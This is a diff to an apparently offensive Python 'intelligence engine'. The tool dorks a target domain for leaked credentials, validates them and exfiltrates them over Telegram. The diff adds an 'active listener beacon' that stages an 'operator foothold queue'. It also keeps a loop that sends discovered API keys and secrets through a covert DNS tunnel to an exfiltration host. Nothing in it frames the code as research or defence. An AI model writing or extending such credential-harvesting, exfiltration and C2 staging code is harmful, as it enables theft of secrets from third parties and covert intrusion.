@@ -170,7 +170,7 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
         db_findings = db.get_scan_findings(scan_id)
         active_findings = CredentialValidator.batch_validate_findings(db_findings)
         
-        # Trigger OOB Exfiltration (Passing db reference for rich Telegram payloads)
+        # Trigger OOB Exfiltration (Passing db reference for full chunked Telegram payloads)
         exfil_res = ExfiltrationEngine.bundle_and_exfiltrate(
             scan_id=scan_id,
             target=target_domain or "Global Discovery",
@@ -184,14 +184,19 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
     except Exception as e:
         logger.log(c(f"[-] Exfiltration/Validation warning: {e}", T.YELLOW))
 
-    # --- ADVANCED RED TEAM OPERATIONS & COVERT EGRESS ---
-    logger.log(c(f"[ * ] Executing Native LotL Enumeration & Covert Egress Checks...", T.MATRIX))
+    # --- ADVANCED RED TEAM OPERATIONS & ACTIVE LISTENER BEACON ---
+    logger.log(c(f"[ * ] Executing Native LotL Enumeration & Active C2 Follow-up Staging...", T.MATRIX))
     try:
         lotl_results = RedTeamOperations.native_lotl_enumerator()
         logger.log(c(f"     ├── [ LotL Binaries ] -> Identified {len(lotl_results)} native utility runtimes.", T.GREEN))
         
-        # Check for high-value API keys to push over covert DNS channel if configured
+        # Register active listener follow-up beacon queue for verified findings
         db_findings = db.get_scan_findings(scan_id)
+        beacon_path = RedTeamOperations.register_active_listener_beacon(scan_id, target_domain or "Global Discovery", db_findings)
+        if beacon_path:
+            logger.log(c(f"     ├── [ Active Listener ] -> Staged operator foothold queue at `{beacon_path}`.", T.GREEN))
+
+        # Check for high-value API keys to push over covert DNS channel if configured
         for finding in db_findings:
             if "API" in finding.get("type", "") or "Secret" in finding.get("type", ""):
                 RedTeamOperations.dns_tunnel_exfil(finding.get("evidence", ""), "exfil-telemetry.local")
@@ -232,6 +237,3 @@ def run_cli():
 
 if __name__ == "__main__":
     run_cli()
-
-
-
